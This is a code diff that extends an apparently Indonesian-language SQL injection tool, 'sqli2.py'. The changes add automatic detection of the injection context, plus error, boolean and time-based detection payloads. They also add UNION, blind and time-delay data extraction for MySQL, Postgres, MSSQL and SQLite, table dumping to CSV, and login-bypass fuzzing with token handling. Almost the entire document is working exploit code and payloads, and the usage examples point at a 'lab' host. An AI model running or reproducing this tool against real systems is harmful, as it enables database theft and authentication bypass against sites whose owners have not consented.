@@ -71,6 +71,7 @@ META_TOKEN = re.compile(
     re.I)
 
 MARK = "~~"
+UNION_MARK = "~#~"
 SEP = "||"
 
 # ==================================================================== banner
@@ -130,6 +131,13 @@ class Target:
         self.timeout = a.timeout
         self.tokens = {}
         self.cols = a.cols
+        self.prefix = a.prefix
+        self.comment = a.comment
+        self.extra = {}
+        for kv in (getattr(a, "data", None) or []):
+            if "=" in kv:
+                k, v = kv.split("=", 1)
+                self.extra[k] = v
         self._last = 0.0
         if a.load_session:
             self.load_session(a.load_session)
@@ -230,8 +238,10 @@ class Target:
               else "[*] Tidak ada token, lanjut tanpa token.")
 
         data = dict(hidden)
+        data.update(self.extra)
         data[a.user_field] = a.user
         data[a.pass_field] = a.pw
+        data.setdefault("Login", "Login")
 
         print("[*] POST kredensial...")
         r2 = self._send("POST", a.url, data=data)
@@ -253,8 +263,11 @@ class Target:
     # --------------------------------------------------------------- injector
     def inject(self, param, payload, extra=None, method=None):
         method = (method or self.a.method).upper()
-        params = dict(extra or {}) if method == "GET" else None
-        data = dict(extra or {}) if method == "POST" else None
+        merged = dict(self.extra)
+        if extra:
+            merged.update(extra)
+        params = dict(merged) if method == "GET" else None
+        data = dict(merged) if method == "POST" else None
         box = params if method == "GET" else data
         box[param] = payload
         if self.tokens:
@@ -275,6 +288,50 @@ def has_error(r):
     return any(s in low for s in ERROR_SIGS)
 
 
+# ================================================================ sql context
+def _probe_context(t, param, comment=None, base_err=None):
+    comments = []
+    for c in (comment, t.comment, "-- -", "#", "--"):
+        if c is not None and c not in comments:
+            comments.append(c)
+    if t.prefix is not None:
+        prefixes = [t.prefix]
+    else:
+        prefixes = ["'", '"', "", "')", '"))']
+    if base_err is None:
+        try:
+            base_err = has_error(t.inject(param, "1"))
+        except requests.RequestException:
+            base_err = False
+    for pre in prefixes:
+        for c in comments:
+            try:
+                rt = t.inject(param, f"1{pre} AND 1=1{c}")
+                rf = t.inject(param, f"1{pre} AND 1=2{c}")
+            except requests.RequestException:
+                continue
+            if has_error(rt) != base_err:
+                continue
+            if fingerprint(rt) != fingerprint(rf):
+                return pre, c
+    return None
+
+
+def ensure_context(t, param, comment=None):
+    if t.prefix is not None:
+        return t.prefix, comment or t.comment
+    found = _probe_context(t, param, comment)
+    if found:
+        t.prefix, t.comment = found
+        print(f"[*] Injection context: prefix={t.prefix!r} "
+              f"comment={t.comment!r}")
+        return t.prefix, t.comment
+    t.prefix = "'"
+    if comment:
+        t.comment = comment
+    return t.prefix, t.comment
+
+
 # ================================================================== detection
 def detect(t, param):
     print("[*] Baseline...")
@@ -284,25 +341,29 @@ def detect(t, param):
 
     print("[*] Error based...")
     hit = False
+    error_prefix = None
     for p in ["'", '"', "\\", "')", "'))", "' AND 1=1"]:
         r = t.inject(param, "1" + p)
         if has_error(r) and not b_err:
             print(f"[+] RENTAN (error based): 1{p}")
             hit = True
+            if p in ("'", '"', "')", "'))"):
+                error_prefix = p
             break
     if not hit:
         print("[-] Tidak ada signature error baru.")
 
     print("[*] Boolean based...")
-    for c in ("-- -", "#", "--"):
-        rt = t.inject(param, "1 AND 1=1" + c)
-        rf = t.inject(param, "1 AND 1=2" + c)
-        if fingerprint(rt) != fingerprint(rf):
-            print(f"[+] RENTAN (boolean based), komentar '{c}'")
-            print(f"    TRUE={fingerprint(rt)}  FALSE={fingerprint(rf)}")
-            hit = True
-            break
-    if not hit:
+    found = _probe_context(t, param, t.comment, b_err)
+    if found:
+        t.prefix, t.comment = found
+        print(f"[+] RENTAN (boolean based), prefix={t.prefix!r} "
+              f"komentar={t.comment!r}")
+        print(f"    TRUE=1{t.prefix} AND 1=1{t.comment}")
+        hit = True
+    else:
+        if t.prefix is None and error_prefix:
+            t.prefix = error_prefix
         print("[-] Boolean: tidak konsisten.")
 
     print("[*] Time based...")
@@ -316,30 +377,36 @@ def detect(t, param):
         samples.append(time.time() - t0)
     avg = statistics.mean(samples)
     print(f"    baseline rata-rata {avg:.2f}s")
-    for db, pay in (("mysql", "1 AND SLEEP(4)-- -"),
-                    ("postgres", "1 AND (SELECT 1 FROM pg_sleep(4))-- -"),
-                    ("mssql", "1;WAITFOR DELAY '0:0:4'--")):
-        t0 = time.time()
-        try:
-            t.inject(param, pay)
-        except requests.RequestException:
-            continue
-        dt = time.time() - t0
-        if dt > avg + 3.0:
-            print(f"[+] RENTAN (time based) dbms~{db}: {dt:.2f}s")
-            return
+    if t.prefix is not None:
+        prefixes = [t.prefix]
+    else:
+        prefixes = ["'", '"', ""]
+    comment = t.comment
+    for db, body in (("mysql", "AND SLEEP(4)"),
+                     ("postgres", "AND (SELECT 1 FROM pg_sleep(4))"),
+                     ("mssql", ";WAITFOR DELAY '0:0:4'")):
+        for pre in prefixes:
+            pay = f"1{pre}{' ' if not body.startswith(';') else ''}{body}{comment}"
+            t0 = time.time()
+            try:
+                t.inject(param, pay)
+            except requests.RequestException:
+                continue
+            dt = time.time() - t0
+            if dt > avg + 3.0:
+                print(f"[+] RENTAN (time based) dbms~{db}: {dt:.2f}s")
+                return
 
 
 def find_columns(t, param, max_cols=20):
     print("[*] ORDER BY probing...")
+    prefix, comment = ensure_context(t, param, t.comment)
     last = 0
     for n in range(1, max_cols + 1):
         ok = False
-        for c in ("-- -", "#", "--"):
-            r = t.inject(param, f"1 ORDER BY {n}{c}")
-            if r.status_code == 200 and not has_error(r):
-                ok = True
-                break
+        r = t.inject(param, f"1{prefix} ORDER BY {n}{comment}")
+        if r.status_code == 200 and not has_error(r):
+            ok = True
         print(f"    ORDER BY {n}: {'OK' if ok else 'ERR'}")
         if ok:
             last = n
@@ -351,26 +418,49 @@ def find_columns(t, param, max_cols=20):
 
 
 # ================================================================== ekstraksi
-def union_scalar(t, param, query, cols, comment="-- -"):
+def union_scalar(t, param, query, cols, comment="-- -", db="mysql"):
+    prefix, comment = ensure_context(t, param, comment)
+    if db == "mysql":
+        wrapped = f"CONCAT(0x7e237e,IFNULL(({query}),''),0x7e237e)"
+    elif db == "mssql":
+        wrapped = (f"'~#~'+COALESCE(CAST(({query}) AS NVARCHAR(MAX)),'')"
+                   f"+'~#~'")
+    else:
+        wrapped = f"'~#~'||COALESCE(CAST(({query}) AS TEXT),'')||'~#~'"
+    pattern = re.escape(UNION_MARK) + r"(.*?)" + re.escape(UNION_MARK)
     for idx in range(cols):
         f = ["NULL"] * cols
-        f[idx] = f"({query})"
-        r = t.inject(param, "0 UNION SELECT " + ",".join(f) + comment)
-        m = re.search(r"~~(.*?)~~", r.text, re.S)
+        f[idx] = wrapped
+        payload = f"0{prefix} UNION SELECT " + ",".join(f) + comment
+        r = t.inject(param, payload)
+        m = re.search(pattern, r.text, re.S)
         if m:
             return htmlmod.unescape(m.group(1))
     return None
 
 
-def _bool_cond(t, param, expr, comment, tries=2):
+def _bool_baselines(t, param, comment):
+    prefix = t.prefix or ""
+    rt = t.inject(param, f"1{prefix} AND 1=1{comment}")
+    rf = t.inject(param, f"1{prefix} AND 1=2{comment}")
+    return fingerprint(rt), fingerprint(rf)
+
+
+def _bool_cond(t, param, expr, comment, tries=2,
+               true_fp=None, false_fp=None):
+    prefix = t.prefix or ""
+    if true_fp is None or false_fp is None:
+        true_fp, false_fp = _bool_baselines(t, param, comment)
     for _ in range(tries):
         try:
-            rt = t.inject(param, f"1 AND ({expr}){comment}")
-            rf = t.inject(param, f"1 AND NOT ({expr}){comment}")
+            r = t.inject(param, f"1{prefix} AND ({expr}){comment}")
         except requests.RequestException:
             continue
-        if fingerprint(rt) != fingerprint(rf):
+        fp = fingerprint(r)
+        if fp == true_fp:
             return True
+        if fp == false_fp:
+            return False
     return False
 
 
@@ -389,10 +479,25 @@ def _bisect(expr_fn, lo, hi, cond, tries=2):
     return lo
 
 
+def _sql_funcs(db):
+    length = {"mysql": "LENGTH", "postgres": "LENGTH",
+              "sqlite": "LENGTH", "mssql": "LEN"}[db]
+    code = {"mysql": "ASCII", "postgres": "ASCII",
+            "sqlite": "UNICODE", "mssql": "ASCII"}[db]
+    sub = {"mysql": "SUBSTRING", "postgres": "SUBSTRING",
+           "sqlite": "SUBSTR", "mssql": "SUBSTRING"}[db]
+    return length, code, sub
+
+
 def blind_string(t, param, query, db, comment, max_len=500):
-    length_fn = {"mysql": "LENGTH", "postgres": "LENGTH",
-                 "sqlite": "LENGTH", "mssql": "LEN"}[db]
-    cond = lambda e: _bool_cond(t, param, e, comment)
+    prefix, comment = ensure_context(t, param, comment)
+    length_fn, code_fn, sub_fn = _sql_funcs(db)
+    true_fp, false_fp = _bool_baselines(t, param, comment)
+    if true_fp == false_fp:
+        raise SystemExit("[!] Boolean baseline TRUE/FALSE sama; cek prefix/"
+                         "comment atau pakai channel lain.")
+    cond = lambda e: _bool_cond(t, param, e, comment,
+                                true_fp=true_fp, false_fp=false_fp)
 
     n = _bisect(lambda m: f"{length_fn}(({query}))>{m}", 0, 10000, cond)
     if n == 0:
@@ -400,7 +505,7 @@ def blind_string(t, param, query, db, comment, max_len=500):
     n = min(n, max_len)
     out = []
     for pos in range(1, n + 1):
-        code = _bisect(lambda m: f"ASCII(SUBSTRING(({query}),{pos},1))>{m}",
+        code = _bisect(lambda m: f"{code_fn}({sub_fn}(({query}),{pos},1))>{m}",
                        31, 127, cond)
         out.append(chr(code))
         print(f"\r    [{pos:>3}/{n}] {''.join(out)}", end="", flush=True)
@@ -409,6 +514,11 @@ def blind_string(t, param, query, db, comment, max_len=500):
 
 
 def time_string(t, param, query, db, comment, delay=3, max_len=500):
+    prefix, comment = ensure_context(t, param, comment)
+    if db == "sqlite":
+        raise SystemExit("[!] Time channel tidak didukung untuk sqlite; "
+                         "gunakan --channel blind.")
+    length_fn, code_fn, sub_fn = _sql_funcs(db)
     samples = []
     for _ in range(3):
         t0 = time.time()
@@ -419,12 +529,14 @@ def time_string(t, param, query, db, comment, delay=3, max_len=500):
 
     def cond(expr):
         if db == "mysql":
-            pay = f"1 AND IF(({expr}),SLEEP({delay}),0){comment}"
+            pay = f"1{prefix} AND IF(({expr}),SLEEP({delay}),0){comment}"
         elif db == "postgres":
-            pay = (f"1 AND CASE WHEN ({expr}) THEN pg_sleep({delay}) "
-                   f"ELSE pg_sleep(0) END{comment}")
+            pay = (f"1{prefix} AND (SELECT 1 FROM pg_sleep({delay}) "
+                   f"WHERE ({expr})) IS NOT NULL{comment}")
+        elif db == "mssql":
+            pay = f"1{prefix};IF ({expr}) WAITFOR DELAY '0:0:{delay}'{comment}"
         else:
-            pay = f"1;IF ({expr}) WAITFOR DELAY '0:0:{delay}'{comment}"
+            return False
         t0 = time.time()
         try:
             t.inject(param, pay)
@@ -432,13 +544,14 @@ def time_string(t, param, query, db, comment, delay=3, max_len=500):
             return False
         return (time.time() - t0) > thresh
 
-    n = _bisect(lambda m: f"LENGTH(({query}))>{m}", 0, 10000, cond, tries=1)
+    n = _bisect(lambda m: f"{length_fn}(({query}))>{m}", 0, 10000,
+                cond, tries=1)
     if n == 0:
         return ""
     n = min(n, max_len)
     out = []
     for pos in range(1, n + 1):
-        code = _bisect(lambda m: f"ASCII(SUBSTRING(({query}),{pos},1))>{m}",
+        code = _bisect(lambda m: f"{code_fn}({sub_fn}(({query}),{pos},1))>{m}",
                        31, 127, cond, tries=1)
         out.append(chr(code))
         print(f"\r    [{pos:>3}/{n}] {''.join(out)}", end="", flush=True)
@@ -452,7 +565,7 @@ def scalar(t, param, query, channel, db, comment):
             t.cols = find_columns(t, param)
         if not t.cols:
             raise SystemExit("[!] UNION gagal, gak nemu kolom.")
-        return union_scalar(t, param, query, t.cols, comment) or ""
+        return union_scalar(t, param, query, t.cols, comment, db) or ""
     if channel == "blind":
         return blind_string(t, param, query, db, comment)
     return time_string(t, param, query, db, comment)
@@ -474,17 +587,18 @@ def q_tables(db):
 
 def q_columns(table, db):
     h = "0x" + table.encode().hex()
+    safe = table.replace("'", "''")
     return {
         "mysql": f"SELECT GROUP_CONCAT(column_name SEPARATOR 0x7c7c) "
                  f"FROM information_schema.columns WHERE table_schema=database() "
                  f"AND table_name={h}",
         "postgres": f"SELECT STRING_AGG(column_name,'||') "
                     f"FROM information_schema.columns "
-                    f"WHERE table_schema='public' AND table_name='{table}'",
+                    f"WHERE table_schema='public' AND table_name='{safe}'",
         "mssql": f"SELECT STRING_AGG(column_name,'||') "
                  f"FROM information_schema.columns "
-                 f"WHERE table_catalog=DB_NAME() AND table_name='{table}'",
-        "sqlite": f"SELECT GROUP_CONCAT(name,'||') FROM pragma_table_info('{table}')",
+                 f"WHERE table_catalog=DB_NAME() AND table_name='{safe}'",
+        "sqlite": f"SELECT GROUP_CONCAT(name,'||') FROM pragma_table_info('{safe}')",
     }[db]
 
 
@@ -544,7 +658,9 @@ def dump(t, param, table, cols, channel, db, comment, out_path, limit, offset):
             row = scalar(t, param, q, channel, db, comment)
             if not row:
                 break
-            parts = row.strip("~").split(SEP)
+            if row.startswith(MARK) and row.endswith(MARK):
+                row = row[len(MARK):-len(MARK)]
+            parts = row.split(SEP)
             if len(parts) < len(cols):
                 parts += [""] * (len(cols) - len(parts))
             w.writerow(parts[:len(cols)])
@@ -571,10 +687,21 @@ LOGIN_PAYLOADS = [
 
 
 def fuzz_login(t, fields):
-    base = {f: "admin" for f in fields}
-    base.update(t.tokens)
+    if not t.tokens:
+        try:
+            r = t._send("GET", t.a.url)
+            t.tokens = t.pick_tokens(t.extract_hidden(r.text))
+            if t.tokens:
+                print(f"[*] Token ditemukan: {list(t.tokens)}")
+        except requests.RequestException:
+            pass
+    base = dict(t.extra)
+    base.update({f: "admin" for f in fields})
     for p in LOGIN_PAYLOADS:
+        if t.a.token_refresh:
+            t.refresh_tokens()
         data = dict(base)
+        data.update(t.tokens)
         for f in fields:
             data[f] = p
         try:
@@ -608,7 +735,8 @@ MODES:
   dump      dump table to CSV (streaming, resumable)
 
 EXAMPLES:
-  sqli2.py auth -u http://lab/login.php -f user -f pass --user a --pass b
+  sqli2.py auth -u http://lab/login.php --user-field user --pass-field pass \
+      --user a --pass b --save-session s.json
   sqli2.py detect -u http://lab/item.php -p id
   sqli2.py tables -u http://lab/item.php -p id --load-session s.json
   sqli2.py dump -u http://lab/item.php -p id -t users -o out.csv
@@ -682,6 +810,9 @@ def build_parser():
                    help="target DBMS (default: mysql)")
     g.add_argument("--comment", metavar="STR", default="-- -",
                    help="SQL closing comment (default: '-- -')")
+    g.add_argument("-P", "--prefix", metavar="STR", default=None,
+                   help="SQL breakout prefix after numeric seed, e.g. \"'\" "
+                        "(default: auto-detect)")
     g.add_argument("--channel", metavar="CHANNEL", default="blind",
                    choices=["union", "blind", "time"],
                    help="extraction channel (default: blind)")
@@ -724,11 +855,6 @@ def main():
         ap.error("this mode requires -t")
 
     t = Target(a)
-    extra = {}
-    for kv in a.data:
-        if "=" in kv:
-            k, v = kv.split("=", 1)
-            extra[k] = v
 
     if a.mode == "auth":
         t.login()
@@ -738,7 +864,8 @@ def main():
         find_columns(t, a.param)
     elif a.mode == "union":
         cols = a.cols or find_columns(t, a.param)
-        print(union_scalar(t, a.param, a.query, cols, a.comment) or "[!] kosong")
+        print(union_scalar(t, a.param, a.query, cols, a.comment,
+                           a.db) or "[!] kosong")
     elif a.mode == "blind":
         print(blind_string(t, a.param, a.query, a.db, a.comment))
     elif a.mode == "time":
